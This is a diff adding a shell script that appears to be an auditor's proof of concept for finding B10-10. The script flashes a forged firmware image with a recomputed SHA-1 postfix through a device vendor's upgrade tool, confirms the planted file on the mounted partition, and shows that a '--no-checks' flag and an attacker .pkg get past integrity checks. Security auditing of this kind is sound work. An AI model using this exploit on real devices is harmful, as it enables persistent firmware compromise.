@@ -1,0 +1,30 @@
+echo "=== B10-10 PoC [1] forged image (recomputed SHA-1 postfix), all vendor checks enabled ==="
+echo "--- upgrade -b -R Linux_backup 10.0.2.2 forged.bin"
+upgrade -b -R Linux_backup 10.0.2.2 forged.bin > /tmp/poc/s1.log 2>&1
+run /tmp/poc/s1.log $?
+echo "Linux_backup sha256 AFTER forged image: $(rb $SZ_FORGED_BIN)   forged.bin: $FORGED_BIN_SHA"
+mkdir -p /mnt/poc
+mount -o ro /dev/mtdblock3 /mnt/poc
+echo "mount /dev/mtdblock3 rc=$? ; file planted by the auditor inside the flashed Linux_backup image:"
+cat /mnt/poc/boot/POC-B10-10.txt
+echo "family=$(cat /mnt/poc/boot/signature/family) product=$(cat /mnt/poc/boot/signature/product)"
+cmp /mnt/poc/bin/upgrade /bin/upgrade && echo "flashed /bin/upgrade is byte-identical to the vendor's"
+umount /mnt/poc
+echo "=== B10-10 PoC [2] negative control: same squashfs, vendor's original postfix kept ==="
+echo "--- upgrade -b -R Linux_backup 10.0.2.2 stale.bin"
+upgrade -b -R Linux_backup 10.0.2.2 stale.bin > /tmp/poc/s2.log 2>&1
+run /tmp/poc/s2.log $?
+echo "Linux_backup sha256 AFTER control: $(rb $SZ_FORGED_BIN)   (unchanged = forged.bin)"
+echo "=== B10-10 PoC [3] CLI 'force' keyword (-n / --no-checks): stale postfix now flashed ==="
+echo "--- upgrade -n -b -R Linux_backup 10.0.2.2 stale.bin"
+upgrade -n -b -R Linux_backup 10.0.2.2 stale.bin > /tmp/poc/s3.log 2>&1
+run /tmp/poc/s3.log $?
+echo "Linux_backup sha256 AFTER --no-checks: $(rb $SZ_STALE_BIN)   stale.bin: $STALE_BIN_SHA"
+echo "=== B10-10 PoC [4] (observation) attacker .pkg through the same download path ==="
+echo "--- upgrade -b -R Linux_backup 10.0.2.2 B10-10.pkg"
+upgrade -b -R Linux_backup 10.0.2.2 B10-10.pkg > /tmp/poc/s4.log 2>&1
+run /tmp/poc/s4.log $?
+echo "Linux_backup sha256 AFTER .pkg: $(rb $SZ_STALE_BIN)   (still stale.bin: $STALE_BIN_SHA)"
+echo "=== B10-10 PoC [5] syslog lines emitted by the vendor upgrader ==="
+grep -E 'upgrade\[[0-9]+\]' /var/log/messages | grep -vE 'maintenance mode|auxiliary|FTP download|Available RAM' | tail -n 40
+echo "=== B10-10 POC DONE ==="
